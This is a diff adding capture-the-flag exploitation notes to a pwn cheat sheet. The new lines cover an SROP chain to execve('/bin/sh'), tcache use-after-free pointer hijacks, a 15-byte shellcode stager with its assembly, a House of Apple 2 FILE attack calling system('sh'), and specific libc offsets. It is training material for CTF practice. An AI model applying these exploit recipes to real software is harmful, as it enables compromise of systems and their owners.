@@ -245,3 +245,11 @@ Over-unmap via mmap(small)/munmap(large) destroys adjacent mappings. Thread stac
 `checksec`, `one_gadget`, `ropper`, `ROPgadget`, `seccomp-tools dump`, `strings libc | grep GLIBC`. See [rop-advanced.md](rop-advanced.md) for full command list and pwntools template.
 
 - **Name-the-vuln answers (vuln):** `fgets` + `printf(buf)` in an unstripped ELF → format string vulnerability → `DELTA{formatstringvulnerability}`. See [format-string.md](format-string.md).
+
+- **2-stage SROP with read into BSS (enclave_final):** `mov rax,0xf; syscall; ret` + SigreturnFrame(rax=0 read(0,BSS,0x400), rsp=BSS, rip=syscall;ret) then stage2 at BSS: `[sigret][frame execve("/bin/sh")]["/bin/sh"]`. See [advanced.md](advanced.md) SROP section.
+- **tcache UAF -> function pointer (pet_notes):** free without nulling; menu "leave message" malloc(same size) reuses chunk -> write `p64(win)` at offset 0; print calls `call [ptr]`. See [heap-techniques.md](heap-techniques.md).
+- **15-byte shellcode stager (baby_shellcode):** mmap RWX + read 15 bytes then call it -> `xor eax,eax; mov rsi,rdi; xor edi,edi; xor edx,edx; mov dl,0x80; syscall; jmp rsi`; stage2 = 13 filler + `eb 00` + execve (push NUL before push "//bin/sh"!).
+- **Kernel initramfs /init leak (my_first_kernel):** check `initramfs.cpio.gz` -> `/init` often has `echo FLAG > /root/flag.txt`; vuln.ko ioctl FREE-no-null UAF = 16 x 0x400 chunks.
+
+- **House of Apple 2 from tcache poison (quantum_clipboard):** overwrite `_IO_2_1_stdout_` with fake FILE: mode=1, _wide_data=self, vtable=_IO_wfile_jumps, fake wide_vtable `__doallocate=system`, flags " sh"; exit → `_IO_flush_all_lockp` → system("sh"). Also safe-linking key = chunk>>12 (leak via tcache fd; encode target = ptr ^ (chunk>>12)).
+- **UAF linked node -> GOT leak (neural_link):** null-deref-free node remains linked; inspect leaks `linked_node->data`; fake node with stimulate_cb=system; libc must match deployed (2.39-0ubuntu8.8: puts 0x87cc0, system 0x58750 — check libc.rip using puts value).
